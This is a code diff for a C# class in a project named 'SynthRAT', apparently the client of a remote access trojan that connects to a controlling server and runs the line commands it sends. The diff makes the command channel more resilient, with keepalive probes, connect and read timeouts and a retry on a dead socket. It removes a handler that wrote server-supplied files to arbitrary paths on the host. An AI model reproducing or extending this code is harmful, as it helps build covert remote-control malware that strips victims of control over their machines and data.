@@ -60,79 +60,109 @@ namespace SynthRAT
 
         public ProtocolClient(string host, int port) { _host = host; _port = port; }
 
-        public async Task ConnectAsync(CancellationToken ct)
-        {
-            _tcp = new TcpClient { NoDelay = true };
-            await _tcp.ConnectAsync(_host, _port, ct);
-            var stream = _tcp.GetStream();
-            _reader = new StreamReader(stream, new UTF8Encoding(false), false, 65536);
-            _writer = new StreamWriter(stream, new UTF8Encoding(false), 65536) { AutoFlush = true, NewLine = "\n" };
-        }
+       public async Task ConnectAsync(CancellationToken ct)
+{
+    _tcp = new TcpClient { NoDelay = true };
+
+    // ── Aggressive keepalive — detect dead connections within ~15s ──────
+    try
+    {
+        _tcp.Client.SetSocketOption(
+            SocketOptionLevel.Socket,
+            SocketOptionName.KeepAlive,
+            true);
+        _tcp.Client.SetSocketOption(
+            SocketOptionLevel.Tcp,
+            SocketOptionName.TcpKeepAliveTime,
+            5);          // seconds before first probe
+        _tcp.Client.SetSocketOption(
+            SocketOptionLevel.Tcp,
+            SocketOptionName.TcpKeepAliveInterval,
+            3);          // seconds between probes
+        _tcp.Client.SetSocketOption(
+            SocketOptionLevel.Tcp,
+            SocketOptionName.TcpKeepAliveRetryCount,
+            3);          // probes before giving up
+    }
+    catch { }
+
+    // ── Connect with timeout ─────────────────────────────────────────────
+    using var connectCts = CancellationTokenSource.CreateLinkedTokenSource(ct);
+    connectCts.CancelAfter(TimeSpan.FromSeconds(10));
+
+    await _tcp.ConnectAsync(_host, _port, connectCts.Token);
+
+    var stream = _tcp.GetStream();
+
+    // ── Read timeout on the stream ───────────────────────────────────────
+    // If no data arrives for 90s, ReadLineAsync returns null → RunAsync exits
+    // → Program.cs retries. That way a hung socket is detected within 90s
+    // instead of 2 hours.
+    try
+    {
+        stream.ReadTimeout = 90_000;
+    }
+    catch { }
+
+    _reader = new StreamReader(stream, new UTF8Encoding(false), false, 65536);
+    _writer = new StreamWriter(stream, new UTF8Encoding(false), 65536)
+    {
+        AutoFlush = true,
+        NewLine = "\n"
+    };
+}
 
         public async Task RunAsync(CancellationToken ct)
+{
+    var emptyReadCount = 0;
+
+    while (_running && !ct.IsCancellationRequested)
+    {
+        string? line;
+        try
         {
-            while (_running && !ct.IsCancellationRequested)
-            {
-                string? line;
-                try { line = await _reader!.ReadLineAsync(ct); }
-                catch { break; }
-                if (line == null) break;
-
-                var trimmed = line.Trim();
-
-                // ── File upload chunks (handled before DispatchAsync) ────
-                if (trimmed.StartsWith("FILE_UPLOAD|DATA|"))
-                {
-                    try
-                    {
-                        _pendingUploadData ??= new MemoryStream();
-                        var b64 = trimmed.Substring("FILE_UPLOAD|DATA|".Length);
-                        var bytes = Convert.FromBase64String(b64);
-                        _pendingUploadData.Write(bytes, 0, bytes.Length);
-                        await SendAsync($"FILE_UPLOAD|ACK|{_pendingUploadData.Length}");
-                    }
-                    catch (Exception e)
-                    {
-                        await SendAsync($"FILE_OP|{{\"success\":false,\"error\":\"chunk error: {Escape(e.Message)}\"}}");
-                    }
-                    continue;
-                }
-
-                if (trimmed == "FILE_UPLOAD|END")
-                {
-                    try
-                    {
-                        if (_pendingUploadData != null && !string.IsNullOrEmpty(_pendingUploadPath))
-                        {
-                            var dir = Path.GetDirectoryName(_pendingUploadPath);
-                            if (!string.IsNullOrEmpty(dir) && !Directory.Exists(dir))
-                                Directory.CreateDirectory(dir);
-                            File.WriteAllBytes(_pendingUploadPath, _pendingUploadData.ToArray());
-                            await SendAsync($"FILE_OP|{{\"success\":true,\"written\":{_pendingUploadData.Length}}}");
-                        }
-                        else
-                        {
-                            await SendAsync("FILE_OP|{\"success\":false,\"error\":\"no upload in progress\"}");
-                        }
-                    }
-                    catch (Exception e)
-                    {
-                        await SendAsync($"FILE_OP|{{\"success\":false,\"error\":\"write error: {Escape(e.Message)}\"}}");
-                    }
-                    finally
-                    {
-                        _pendingUploadData?.Dispose();
-                        _pendingUploadData = null;
-                        _pendingUploadPath = null;
-                        _pendingUploadSize = 0;
-                    }
-                    continue;
-                }
-
-                try { await DispatchAsync(trimmed); }
-                catch (Exception ex) { await SendAsync("ERR|" + Escape(ex.Message)); }
-            }
+            line = await _reader!.ReadLineAsync(ct);
         }
+        catch (OperationCanceledException)
+        {
+            break;
+        }
+        catch (IOException)
+        {
+            // Socket died — break so Program.cs retries
+            break;
+        }
+        catch
+        {
+            break;
+        }
+
+        if (line == null)
+        {
+            // EOF — socket closed
+            break;
+        }
+
+        if (string.IsNullOrWhiteSpace(line))
+        {
+            emptyReadCount++;
+            if (emptyReadCount > 10) break; // too many empty lines → dead
+            continue;
+        }
+        emptyReadCount = 0;
+
+        try
+        {
+            await DispatchAsync(line.Trim());
+        }
+        catch (Exception ex)
+        {
+            try { await SendAsync("ERR|" + Escape(ex.Message)); } catch { }
+        }
+    }
+
+    _running = false;
+}
 
         private async Task DispatchAsync(string line)
         {
